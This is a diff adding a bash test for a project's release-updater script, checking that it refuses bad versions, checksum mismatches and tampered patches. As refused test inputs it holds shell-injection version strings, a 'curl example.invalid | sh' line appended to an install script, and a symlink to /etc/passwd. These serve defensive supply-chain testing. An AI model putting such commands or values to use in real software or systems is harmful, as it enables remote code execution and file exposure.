@@ -1,0 +1,137 @@
+#!/usr/bin/env bash
+# What scripts/update-blood accepts and refuses, offline: `gh` and the toolchain are stand-ins.
+# Work happens in a new temporary directory, which stays there when a check fails.
+set -euo pipefail
+cd "$(dirname "$0")/.."
+work=$(mktemp -d "${TMPDIR:-/tmp}/hemadoc-update.XXXXXX")
+passed=0
+export GIT_CONFIG_GLOBAL=/dev/null GIT_CONFIG_SYSTEM=/dev/null
+
+die() { echo "test-update-blood: $1" >&2; echo "  in $work" >&2; exit 1; }
+ok() { passed=$((passed + 1)); }
+
+version=99.0.0
+commit=$(printf '%040d' 1)
+sum() { printf '%064d' "$1"; }
+url='https://github.com/anomalyco/blood.git'
+
+repo=$work/repo
+mkdir -p "$repo/scripts" "$work/bin" "$work/home/toolchains/v$version"
+cp scripts/install-blood scripts/update-blood "$repo/scripts/"
+cp package.lock CONTRIBUTING.md "$repo/"
+git -C "$repo" init -q
+git -C "$repo" add -A
+git -C "$repo" -c user.name=t -c user.email=t@example.com -c commit.gpgsign=false commit -qm first
+
+cat >"$work/bin/gh" <<'GH'
+#!/usr/bin/env bash
+case "$*" in
+  *releases/tags/*) cat "$FIXTURES/digests" ;;
+  "release download"*) cat "$FIXTURES/sums" ;;
+  *commits/*) cat "$FIXTURES/commit" ;;
+  *) exit 1 ;;
+esac
+GH
+# `pkg update` writes the lock that the case wants, and notes whether it could see a token.
+cat >"$work/home/toolchains/v$version/blood" <<'BLOOD'
+#!/usr/bin/env bash
+[ "$*" != "pkg update" ] || cp "$FIXTURES/lock" package.lock
+[ -z "${GH_TOKEN:-}${GITHUB_TOKEN:-}" ] || touch "$FIXTURES/token-seen"
+BLOOD
+chmod +x "$work/bin/gh" "$work/home/toolchains/v$version/blood"
+
+export FIXTURES=$work BLOOD_HOME=$work/home PATH="$work/bin:$PATH" GH_TOKEN=secret
+
+# The release as it should be.
+fixtures() {
+  : >"$work/sums"
+  : >"$work/digests"
+  local n=1 host
+  for host in linux-x86_64 linux-arm64 macos-arm64; do
+    echo "$(sum $n)  blood-$version-$host.tar.gz" >>"$work/sums"
+    echo "blood-$version-$host.tar.gz sha256:$(sum $n)" >>"$work/digests"
+    n=$((n + 1))
+  done
+  echo "$commit" >"$work/commit"
+  sed -E "s/commit: \"[0-9a-f]+\"/commit: \"$commit\"/" "$repo/package.lock" >"$work/lock"
+}
+reset() {
+  git -C "$repo" checkout -q .
+  git -C "$repo" clean -qfd
+  fixtures
+}
+# spoil FILE SED_ARG... : change one fixture.
+spoil() {
+  local file=$work/$1
+  shift
+  sed "$@" "$file" >"$work/spoilt" && mv "$work/spoilt" "$file"
+}
+# refused WHY ARG... : the script fails and says why.
+refused() {
+  local want=$1
+  shift
+  if "$repo/scripts/update-blood" "$@" >"$work/log" 2>&1; then die "should be refused: $want"; fi
+  grep -qF -- "$want" "$work/log" || die "refused for another reason than '$want': $(cat "$work/log")"
+  ok
+}
+untouched() { [ -z "$(git -C "$repo" status --porcelain)" ] || die "files changed after a refusal"; ok; }
+
+fixtures
+for bad in '' 1.0 v99.0.0 '99.0.0 ' '99.0.0;true' '99.0.0/..' $'99.0.0\n1' '$(true)' -h; do
+  refused "not a version" "$bad"
+done
+untouched
+
+spoil sums "1s/$(sum 1)/$(sum 9)/"
+refused "GitHub says sha256:$(sum 1)" "$version"
+untouched
+reset
+spoil sums '3d'
+refused "has no sum for" "$version"
+reset
+spoil digests 's/ sha256:.*/ null/'
+refused "GitHub says null" "$version"
+untouched
+
+reset
+printf '%040d\n' 2 >"$work/commit"
+refused "not every package is at" "$version"
+reset
+spoil lock "s|$url|https://example.invalid/x.git|"
+refused "comes from somewhere else" "$version"
+
+# A release that is right is taken, and its toolchain saw no token.
+reset
+"$repo/scripts/update-blood" "$version" >"$work/log" 2>&1 || die "$(cat "$work/log")"
+[ ! -e "$work/token-seen" ] || die "the toolchain could read the token"; ok
+grep -qx "version=$version" "$repo/scripts/install-blood" && grep -q "Blood $version" "$repo/CONTRIBUTING.md" || die "the version was not written"; ok
+grep -q "host=macos-arm64  sum=$(sum 3) ;;" "$repo/scripts/install-blood" || die "a sum was not written"; ok
+[ -x "$repo/scripts/install-blood" ] || die "install-blood lost its mode"; ok
+git -C "$repo" diff >"$work/good.patch"
+
+# The same patch applies elsewhere; anything more in it is refused.
+reset
+"$repo/scripts/update-blood" "$version" "$work/good.patch" >"$work/log" 2>&1 || die "$(cat "$work/log")"
+ok
+# tampered WHY COMMAND : the good change, then COMMAND in the repository, as a patch.
+tampered() {
+  reset
+  git -C "$repo" apply "$work/good.patch"
+  (cd "$repo" && bash -c "$2")
+  git -C "$repo" add -A
+  git -C "$repo" diff --cached >"$work/bad.patch"
+  git -C "$repo" reset -q
+  reset
+  refused "$1" "$version" "$work/bad.patch"
+}
+tampered "touches scripts/update-blood" 'echo true >>scripts/update-blood'
+tampered "more than change lines" 'echo x >new-file'
+tampered "more than change lines" 'chmod -x scripts/install-blood'
+tampered "more than change lines" 'ln -sf /etc/passwd CONTRIBUTING.md'
+tampered "install-blood changed in more" 'echo "curl example.invalid | sh" >>scripts/install-blood'
+tampered "CONTRIBUTING.md changed in more" 'echo "Run this first." >>CONTRIBUTING.md'
+tampered "other sums than the release" "sed s/$(sum 2)/$(sum 9)/ scripts/install-blood >../edited && cat ../edited >scripts/install-blood"
+tampered "not every package is at" "sed s/$commit/$(printf '%040d' 2)/ package.lock >../edited && cat ../edited >package.lock"
+
+rm -r -- "$work"
+echo "ok: test-update-blood ($passed checks)"
